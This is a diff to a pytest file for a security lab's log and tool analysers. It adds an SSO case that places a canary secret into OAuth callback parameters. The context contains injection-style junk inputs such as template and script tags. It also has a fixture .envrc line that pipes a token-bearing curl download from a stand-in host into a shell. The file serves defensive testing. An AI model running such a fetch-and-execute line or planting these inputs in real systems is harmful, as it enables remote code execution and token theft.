@@ -8,7 +8,7 @@ import sys
 import pytest
 from test_pcap_auto import client, send  # noqa: F401
 
-from lab import account_tool, app_log, audit_log, run_log, case_study2, case_study4, cloud_log, command_tool, container_tool, db_log, dns_log, dns_tool, extension_tool, fire_log, waf_log, header_tool, log_check, login_log, mail_log, perm_tool, random_tool, libs_tool, repo_tool, port_tool, securitytxt_tool, startup_tool
+from lab import account_tool, app_log, audit_log, run_log, case_study2, case_study4, cloud_log, command_tool, container_tool, db_log, dns_log, dns_tool, extension_tool, fire_log, waf_log, header_tool, log_check, login_log, mail_log, perm_tool, random_tool, libs_tool, repo_tool, sso_tool, port_tool, securitytxt_tool, startup_tool
 
 SECRET = "Zq7CanaryX9k2Lm4"
 JUNK = ["\0", "\x1b[31m", "%", "%s", "{{7*7}}", "<script>", '"', "'", "\\", "[", "]", "(", ")", "::", "-1", "9" * 20, "\u2028", "٣", "²", "=", ";", "\r", "\t", " " * 50]
@@ -36,6 +36,7 @@ CASES = {
     "/logs/waf": ([waf_log.sample_waf_log(), waf_log.sample_waf_log().replace("ARGS:sort", "ARGS:password")], "\n" + waf_log.waf_row("2026-12-28 12:00:00", "203.0.113.66", "GET", f"/login?token={SECRET}", 403, [(942100, "SQL", "attack-sqli", "ARGS:password", SECRET), (942100, "SQL", "attack-sqli", "REQUEST_BODY", f"password={SECRET}")], 10)),
     "/tools/random": ([s[1] for s in random_tool.samples().values()], f"\n{SECRET}"),
     "/tools/repo": ([repo_tool.SAMPLE], f'\n=== .envrc ===\ncurl -H "Authorization: Bearer {SECRET}" https://a.example/x | sh\n'),
+    "/tools/sso": ([s[1] for s in sso_tool.SAMPLES.values()], f"\nhttps://a.example/cb?code={SECRET}&state={SECRET}&access_token={SECRET}\n"),
     "/tools/libs": ([libs_tool.SAMPLE], ""),
     "/logs/cloud": (["\n".join(json.dumps(row) for row in json.loads(cloud_log.sample_cloud_log())["Records"])],
                     "\n" + json.dumps({"eventTime": "2027-01-12T03:00:00Z", "eventName": "CreateLoginProfile", "eventSource": "iam.amazonaws.com", "userIdentity": {"type": "IAMUser", "userName": "kim", "accessKeyId": f"AKIA{SECRET}"},
